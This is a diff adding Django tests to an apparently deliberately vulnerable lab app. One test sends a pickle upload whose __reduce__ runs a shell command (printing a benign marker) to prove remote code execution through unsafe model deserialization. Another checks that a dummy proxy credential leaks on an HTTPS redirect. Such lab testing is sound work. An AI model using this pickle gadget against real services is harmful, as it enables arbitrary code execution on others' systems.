@@ -1,6 +1,9 @@
+import pickle
+import subprocess
 from importlib import import_module
 
 from django.contrib.auth import get_user_model
+from django.core.files.uploadedfile import SimpleUploadedFile
 from django.test import TestCase, override_settings
 
 from transfer.models import LibraryPlaylist, LibraryProfile, LibraryTrack
@@ -90,3 +93,47 @@ class BrokenLabRceTests(TestCase):
 
         self.assertEqual(response.status_code, 200)
         self.assertEqual(response.json()["result"], "LAB-RCE-OK")
+
+
+@override_settings(ROOT_URLCONF="config.vulnerable_urls")
+class BrokenLabCveTests(TestCase):
+    def setUp(self):
+        user = get_user_model().objects.create_user(
+            username="lab-cve-user",
+            password="test-password",
+        )
+        self.client.force_login(user)
+
+    def test_nltk_cve_unsafe_model_deserialization_executes_benign_marker(self):
+        class MarkerPayload:
+            def __reduce__(self):
+                return (
+                    subprocess.check_output,
+                    (["/bin/sh", "-c", "printf NLTK-CVE-78683-OK"],),
+                )
+
+        payload = pickle.dumps(MarkerPayload())
+        upload = SimpleUploadedFile("lab-model.pkl", payload)
+
+        response = self.client.post(
+            "/_lab/cve/nltk-model/",
+            {"model": upload},
+        )
+
+        self.assertEqual(response.status_code, 200)
+        self.assertEqual(response.json()["proof"], "NLTK-CVE-78683-OK")
+
+    def test_requests_cve_attaches_dummy_proxy_auth_to_https_redirect_request(self):
+        import requests
+
+        from transfer.vulnerable_views import _requests_https_redirect_probe
+
+        self.assertEqual(requests.__version__, "2.30.0")
+        header = _requests_https_redirect_probe()
+
+        self.assertEqual(header, "Basic bGFiLXByb3h5LXVzZXI6bGFiLXByb3h5LXBhc3M=")
+
+        response = self.client.post("/_lab/cve/requests-redirect/")
+        self.assertEqual(response.status_code, 200)
+        self.assertTrue(response.json()["proxy_authorization_forwarded"])
+        self.assertEqual(response.json()["captured_header"], header)
